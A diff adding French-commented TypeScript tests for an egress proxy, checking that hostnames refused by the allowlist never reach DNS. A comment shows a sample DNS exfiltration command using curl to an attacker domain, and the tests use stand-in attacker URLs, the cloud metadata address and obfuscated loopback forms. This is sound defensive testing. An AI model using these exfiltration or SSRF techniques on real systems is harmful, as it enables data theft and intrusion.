@@ -10,9 +10,11 @@ import {
 import { connect, createServer, type Socket } from "node:net";
 import { publicInternetRanges } from "../../shared/internet-public";
 import {
+  type EgressPolicy,
   type EgressRule,
   egressDecision,
   egressFor,
+  refusalBeforeResolution,
   setEgressPolicy,
   setEgressResolver,
   startEgressFilter,
@@ -617,5 +619,422 @@ describe("le filtre du poste résout par le mandataire", () => {
     await connectThrough(filter.port, "dehors.test:9", "veille");
     expect(sortie.resolus).toEqual([]);
     expect(sortie.tunnels).toEqual([]);
+  });
+});
+
+/** Le résolveur noté : chaque nom demandé, dans l'ordre, et ce qu'il répond. */
+function resolveurNote(reponses: Record<string, string[]>): string[] {
+  const demandes: string[] = [];
+  setEgressResolver(async (nom) => {
+    demandes.push(nom);
+    return reponses[nom] ?? [];
+  });
+  return demandes;
+}
+
+/** Un proxy amont factice, qui accepte tout CONNECT : les tunnels qu'il a ouverts. */
+async function amontFactice(): Promise<{ url: string; tunnels: string[] }> {
+  const tunnels: string[] = [];
+  const amont = createHttpServer((_request, response) =>
+    response.writeHead(404).end(),
+  );
+  amont.on("connect", (request: IncomingMessage, socket: Socket) => {
+    tunnels.push(request.url ?? "");
+    socket.end("HTTP/1.1 200 Connection Established\r\n\r\n");
+  });
+  servers.push(amont);
+  await new Promise<void>((done) => amont.listen(0, "127.0.0.1", done));
+  const { port } = amont.address() as { port: number };
+  return { url: `http://127.0.0.1:${port}`, tunnels };
+}
+
+/**
+ * Escouade (#982) : le mandataire juge un nom avant de le résoudre. Un nom que `SORTIE_HOTES` refuse
+ * quelles que soient ses adresses ne part pas au résolveur, sur aucune voie : sinon une commande du
+ * terminal (`curl -x http://sortie:3128 https://<donnée>.<domaine de l'attaquant>`) ferait sortir une
+ * donnée par le DNS, quelle que soit la liste. Le résolveur est noté (`setEgressResolver`) : la garde
+ * des tests refuse de toute façon une vraie requête DNS.
+ */
+describe("aucun nom refusé ne part au DNS (#982)", () => {
+  /** Une requête HTTP en adresse absolue au mandataire, par une socket : sa réponse brute. */
+  function enClair(port: number, url: string): Promise<string> {
+    const { host } = new URL(url);
+    return new Promise((resolve, reject) => {
+      const socket = connect(port, "127.0.0.1", () =>
+        socket.write(
+          `GET ${url} HTTP/1.1\r\nHost: ${host}\r\nConnection: close\r\n\r\n`,
+        ),
+      );
+      let vu = "";
+      socket.setTimeout(5_000, () => socket.destroy(new Error("timed out")));
+      socket.on("data", (chunk) => {
+        vu += chunk.toString();
+      });
+      socket.on("end", () => resolve(vu));
+      socket.on("error", reject);
+    });
+  }
+
+  async function mandataire(
+    env: Record<string, string>,
+    options: {
+      journal?: (ligne: string) => void;
+      resoudre?: (nom: string) => Promise<string[]>;
+    } = {},
+  ): Promise<number> {
+    const demarre = await demarrerSortie(
+      { SORTIE_ECOUTE: "127.0.0.1", ...env },
+      { journal: () => undefined, ...options, port: 0 },
+    );
+    if (!demarre.ok) throw new Error(demarre.erreur);
+    return demarre.port;
+  }
+
+  test("CONNECT vers un nom absent de SORTIE_HOTES : refusé, et le nom n'est pas demandé au résolveur", async () => {
+    const port = await dehors();
+    const demandes = resolveurNote({ "dehors.test": ["127.0.0.1"] });
+    const journal: string[] = [];
+    const sortie = await mandataire(
+      { SORTIE_HOTES: `dehors.test 127.0.0.1:${port}` },
+      { journal: (ligne) => journal.push(ligne) },
+    );
+    const refus = await connectThrough(
+      sortie,
+      "secret-donnee.attaquant.test:443",
+    );
+    expect(refus).toStartWith("HTTP/1.1 403");
+    expect(journal.at(-1)).toBe(
+      "sortie : connexion refusée vers secret-donnee.attaquant.test:443. secret-donnee.attaquant.test:443 is not on this deployment's network allowlist. Pour l'ouvrir, l'exploitant l'ajoute à SORTIE_HOTES.",
+    );
+    expect(demandes).toEqual([]);
+    // Le nom admis est résolu, puis joint à l'adresse vérifiée, comme avant.
+    expect(await connectThrough(sortie, `dehors.test:${port}`)).toStartWith(
+      "HTTP/1.1 200",
+    );
+    expect(demandes).toEqual(["dehors.test"]);
+  });
+
+  test("HTTP en adresse absolue vers un nom absent : refusé, sans résolution", async () => {
+    const demandes = resolveurNote({});
+    const journal: string[] = [];
+    const sortie = await mandataire(
+      { SORTIE_HOTES: "dehors.test" },
+      { journal: (ligne) => journal.push(ligne) },
+    );
+    const refus = await enClair(
+      sortie,
+      "http://secret-donnee.attaquant.test/fuite?donnee=1",
+    );
+    expect(refus).toStartWith("HTTP/1.1 403");
+    expect(refus).toContain(
+      "secret-donnee.attaquant.test:80 is not on this deployment's network allowlist.",
+    );
+    expect(journal.at(-1)).toStartWith(
+      "sortie : connexion refusée vers secret-donnee.attaquant.test:80.",
+    );
+    expect(demandes).toEqual([]);
+  });
+
+  test("GET /resoudre d'un nom absent, par le port du mandataire : 404, sans résolution", async () => {
+    const demandes = resolveurNote({});
+    const resolus: string[] = [];
+    const sortie = await mandataire(
+      { SORTIE_HOTES: "dehors.test" },
+      {
+        resoudre: async (nom) => {
+          resolus.push(nom);
+          return ["192.0.2.10"];
+        },
+      },
+    );
+    const reponse = await fetch(
+      `http://127.0.0.1:${sortie}/resoudre?nom=secret-donnee.attaquant.test`,
+    );
+    expect(reponse.status).toBe(404);
+    expect(resolus).toEqual([]);
+    expect(demandes).toEqual([]);
+  });
+
+  test("la garde reste entière : un nom admis est résolu et ses adresses jugées ; une adresse en chiffres est jugée sans résolution", async () => {
+    const demandes = resolveurNote({
+      "site.test": ["10.20.30.40"],
+      "public.test": ["93.184.215.14", "127.0.0.1"],
+    });
+    const sortie = await mandataire({ SORTIE_HOTES: "site.test public.test" });
+    // Admis par son nom, il se résout en adresse privée : refusé après résolution, par la garde.
+    const prive = await connectThrough(sortie, "site.test:443");
+    expect(prive).toStartWith("HTTP/1.1 403");
+    expect(prive).toContain("site.test se résout en 10.20.30.40");
+    // Une seule adresse de bouclage parmi des publiques suffit (*DNS rebinding*).
+    expect(await connectThrough(sortie, "public.test:443")).toStartWith(
+      "HTTP/1.1 403",
+    );
+    // Une adresse en chiffres hors de la liste, celle des métadonnées du nuage : refusées.
+    expect(await connectThrough(sortie, "10.20.30.40:443")).toStartWith(
+      "HTTP/1.1 403",
+    );
+    expect(await connectThrough(sortie, "169.254.169.254:80")).toContain(
+      "cloud metadata",
+    );
+    // Une adresse que `isIP` ne lit pas, mais que le résolveur du système lirait (`127.1`,
+    // `2130706433`) : un nom qu'aucune entrée n'admet, refusé avant toute résolution.
+    for (const cible of ["127.1:443", "2130706433:443"])
+      expect(await connectThrough(sortie, cible)).toStartWith("HTTP/1.1 403");
+    expect(demandes).toEqual(["site.test", "public.test"]);
+  });
+
+  test("la règle ne change pas : une adresse écrite admet un nom qui s'y résout, sur son port seulement, et ce nom-là est résolu pour être jugé", async () => {
+    const port = await dehors();
+    const demandes = resolveurNote({ "alias.test": ["127.0.0.1"] });
+    const sortie = await mandataire({
+      SORTIE_HOTES: `dehors.test 127.0.0.1:${port}`,
+    });
+    // Sur le port de l'adresse écrite, un nom absent de la liste peut s'y résoudre : résolu, puis admis.
+    expect(await connectThrough(sortie, `alias.test:${port}`)).toStartWith(
+      "HTTP/1.1 200",
+    );
+    // Sur un autre port, rien ne peut l'admettre : refusé sans résolution.
+    expect(await connectThrough(sortie, "alias.test:443")).toStartWith(
+      "HTTP/1.1 403",
+    );
+    expect(demandes).toEqual(["alias.test"]);
+  });
+
+  test("sous *, un nom est résolu pour être jugé, comme /resoudre le fait ; une adresse privée reste refusée", async () => {
+    const demandes = resolveurNote({ "prive.test": ["10.0.0.5"] });
+    const sortie = await mandataire({ SORTIE_HOTES: "*" });
+    expect(await connectThrough(sortie, "prive.test:443")).toStartWith(
+      "HTTP/1.1 403",
+    );
+    expect(demandes).toEqual(["prive.test"]);
+  });
+
+  test("le SearXNG du déploiement est refusé par son nom sans résolution, même sous une plage qui couvre son port", async () => {
+    const demandes = resolveurNote({ "searxng.test": ["127.0.0.2"] });
+    const sortie = await mandataire({
+      SORTIE_HOTES: "dehors.test 127.0.0.0/8",
+      SEARXNG_URL: "http://searxng.test:8080",
+    });
+    for (const cible of ["searxng.test:8080", "www.searxng.test:8080"]) {
+      const refus = await connectThrough(sortie, cible);
+      expect({ cible, refus: refus.split("\r\n")[0] }).toEqual({
+        cible,
+        refus: "HTTP/1.1 403 Forbidden",
+      });
+      expect(refus).toContain("one of this deployment's own services");
+    }
+    expect(demandes).toEqual([]);
+  });
+
+  test("chaîné au proxy de l'administration, un nom refusé ne part pas non plus au DNS ; un nom admis y part par son nom, comme avant", async () => {
+    const amont = await amontFactice();
+    const demandes = resolveurNote({});
+    // SEARXNG_URL fait résoudre le nom visé, même derrière un proxy amont, pour le comparer au service.
+    const sortie = await mandataire({
+      SORTIE_HOTES: "dehors.test",
+      EGRESS_PROXY_DEFAULT: amont.url,
+      SEARXNG_URL: "http://searxng.test:8080",
+    });
+    expect(
+      await connectThrough(sortie, "secret-donnee.attaquant.test:443"),
+    ).toStartWith("HTTP/1.1 403");
+    expect(
+      await enClair(sortie, "http://secret-donnee.attaquant.test/"),
+    ).toStartWith("HTTP/1.1 403");
+    expect(demandes).toEqual([]);
+    expect(await connectThrough(sortie, "dehors.test:443")).toStartWith(
+      "HTTP/1.1 200",
+    );
+    expect(amont.tunnels).toEqual(["dehors.test:443"]);
+    expect([...demandes].sort()).toEqual(["dehors.test", "searxng.test"]);
+  });
+
+  test("un filtre qui juge les noms d'abord refuse sans résolution dès qu'une des politiques refuse", async () => {
+    const filter = await startEgressFilter({
+      env: {},
+      judgeNamesBeforeResolving: true,
+    });
+    const demandes = resolveurNote({ "site.test": ["10.0.0.5"] });
+    // Sans identifiants, la connexion est jugée par toutes les politiques du poste.
+    setEgressPolicy("veille", {
+      mode: "allowlist_only",
+      rules: [{ type: "domain", value: "site.test" }],
+    });
+    setEgressPolicy("redaction", { mode: "allowlist_only", rules: [] });
+    expect(await connectThrough(filter.port, "site.test:443")).toStartWith(
+      "HTTP/1.1 403",
+    );
+    expect(demandes).toEqual([]);
+  });
+});
+
+/**
+ * Escouade (#982) : `decide` est partagé avec le filtre du poste. Le jugement d'avant la résolution
+ * n'y vaut que pour le mandataire (`judgeNamesBeforeResolving`) : le poste, en direct ou derrière un
+ * proxy amont, résout comme avant. Hors de la composition, son terminal joint le DNS sans le filtre ;
+ * dedans, il ne résout que par le mandataire (plus haut, « le filtre du poste résout par le
+ * mandataire »).
+ */
+describe("hors du mandataire, le filtre du poste résout comme avant #982", () => {
+  test("en direct, un nom est résolu avant d'être jugé, refusé ou non", async () => {
+    const filter = await startEgressFilter({ env: {} });
+    const demandes = resolveurNote({ "ailleurs.test": ["10.0.0.5"] });
+    setEgressPolicy("veille", {
+      mode: "allowlist_only",
+      rules: [{ type: "domain", value: "dehors.test" }],
+    });
+    expect(
+      await connectThrough(filter.port, "ailleurs.test:443", "veille"),
+    ).toStartWith("HTTP/1.1 403");
+    expect(demandes).toEqual(["ailleurs.test"]);
+  });
+
+  test("derrière un proxy amont, un nom n'est résolu que si une règle de plage le demande", async () => {
+    const amont = await amontFactice();
+    const filter = await startEgressFilter({
+      env: { EGRESS_PROXY_DEFAULT: amont.url },
+    });
+    const demandes = resolveurNote({ "ailleurs.test": ["192.0.2.7"] });
+    setEgressPolicy("veille", {
+      mode: "allowlist_only",
+      rules: [{ type: "domain", value: "dehors.test" }],
+    });
+    expect(
+      await connectThrough(filter.port, "ailleurs.test:443", "veille"),
+    ).toStartWith("HTTP/1.1 403");
+    expect(demandes).toEqual([]);
+    setEgressPolicy("veille", {
+      mode: "allowlist_only",
+      rules: [
+        { type: "domain", value: "dehors.test" },
+        { type: "cidr", value: "10.0.0.0/8" },
+      ],
+    });
+    expect(
+      await connectThrough(filter.port, "ailleurs.test:443", "veille"),
+    ).toStartWith("HTTP/1.1 403");
+    expect(demandes).toEqual(["ailleurs.test"]);
+    expect(amont.tunnels).toEqual([]);
+  });
+});
+
+describe("refusalBeforeResolution : la règle de la décision, jugée sans adresse (#982)", () => {
+  test("un nom que rien ne peut admettre est refusé ; un nom qu'une adresse peut encore admettre ne l'est pas", () => {
+    const { policy } = admis("site.fr:443 *.gouv.fr 10.0.0.5:8000");
+    expect(
+      refusalBeforeResolution(policy, "secret.attaquant.test", 443),
+    ).toEqual({
+      allowed: false,
+      reason:
+        "secret.attaquant.test:443 is not on this deployment's network allowlist.",
+    });
+    expect(refusalBeforeResolution(policy, "Site.FR.", 443)).toBeNull();
+    expect(refusalBeforeResolution(policy, "site.fr", 22)).not.toBeNull();
+    expect(refusalBeforeResolution(policy, "albert.gouv.fr", 443)).toBeNull();
+    // 10.0.0.5:8000 admettrait un nom qui s'y résout, sur ce port.
+    expect(
+      refusalBeforeResolution(policy, "secret.attaquant.test", 8000),
+    ).toBeNull();
+    // Une adresse n'a rien à résoudre.
+    expect(refusalBeforeResolution(policy, "10.0.0.6", 443)).toBeNull();
+    expect(refusalBeforeResolution(policy, "[2001:db8::1]", 443)).toBeNull();
+    // Sous `deny_all`, une plage ne rouvre rien ; sous `allow_all`, tout nom peut passer.
+    const plage: EgressRule = { type: "cidr", value: "0.0.0.0/0" };
+    expect(
+      refusalBeforeResolution(
+        { mode: "deny_all", rules: [plage] },
+        "site.fr",
+        443,
+      )?.allowed,
+    ).toBe(false);
+    expect(
+      refusalBeforeResolution({ mode: "allow_all", rules: [] }, "site.fr", 443),
+    ).toBeNull();
+    // Un service refusé l'est par son nom, même sous une plage qui couvre le port.
+    const service: EgressPolicy = {
+      mode: "allowlist_only",
+      rules: [plage],
+      refusedServices: ["searxng.test"],
+    };
+    for (const nom of ["searxng.test", "www.searxng.test"])
+      expect(refusalBeforeResolution(service, nom, 8080)?.reason).toBe(
+        `${nom} is one of this deployment's own services, which no Bot may reach. Bots search with their search tool.`,
+      );
+    // Le refus est dit à qui il s'adresse, comme celui de la décision.
+    expect(
+      refusalBeforeResolution(policy, "ailleurs.test", 443, "person")?.reason,
+    ).toBe("This browser may not open ailleurs.test:443.");
+  });
+
+  test("elle ne refuse jamais ce que la décision admettrait, quelles que soient les adresses du nom", () => {
+    const politiques: EgressPolicy[] = [
+      admis("site.fr:443 *.gouv.fr 10.0.0.5:8000").policy,
+      admis("site.fr 127.0.0.1").policy,
+      admis("*").policy,
+      admis("").policy,
+      {
+        mode: "defaults_plus_allowlist",
+        rules: [{ type: "cidr", value: "172.18.0.0/16", ports: "8080" }],
+      },
+      { mode: "deny_all", rules: [{ type: "cidr", value: "0.0.0.0/0" }] },
+      { mode: "allow_all", rules: [], refusedServices: ["searxng.test"] },
+      {
+        mode: "allowlist_only",
+        rules: [
+          { type: "domain", value: "searxng.test" },
+          { type: "cidr", value: "0.0.0.0/0" },
+        ],
+        refusedServices: ["searxng.test", "172.18.0.9"],
+      },
+    ];
+    const noms = [
+      "site.fr",
+      "x.site.fr",
+      "albert.gouv.fr",
+      "github.com",
+      "secret.attaquant.test",
+      "searxng.test",
+      "www.searxng.test",
+      "127.1",
+      "localhost",
+    ];
+    const reponses = [
+      [],
+      ["93.184.215.14"],
+      ["10.0.0.5"],
+      ["127.0.0.1"],
+      ["169.254.169.254"],
+      ["10.0.0.5", "93.184.215.14"],
+      ["172.18.0.9"],
+      ["2001:4860:4860::8888"],
+    ];
+    let refus = 0;
+    for (const policy of politiques)
+      for (const nom of noms)
+        for (const port of [22, 443, 8000, 8080]) {
+          const avant = refusalBeforeResolution(policy, nom, port);
+          if (!avant) continue;
+          refus++;
+          // Le même refus que la décision sans adresse.
+          expect(avant).toEqual(egressDecision(policy, nom, port));
+          for (const resolu of reponses)
+            for (const services of [[], ["172.18.0.9"]])
+              expect({
+                policy,
+                nom,
+                port,
+                resolu,
+                admis: egressDecision(
+                  policy,
+                  nom,
+                  port,
+                  resolu,
+                  "bot",
+                  services,
+                ).allowed,
+              }).toEqual({ policy, nom, port, resolu, admis: false });
+        }
+    // Pas une preuve vide : bien des noms sont refusés avant toute résolution.
+    expect(refus).toBeGreaterThan(100);
   });
 });
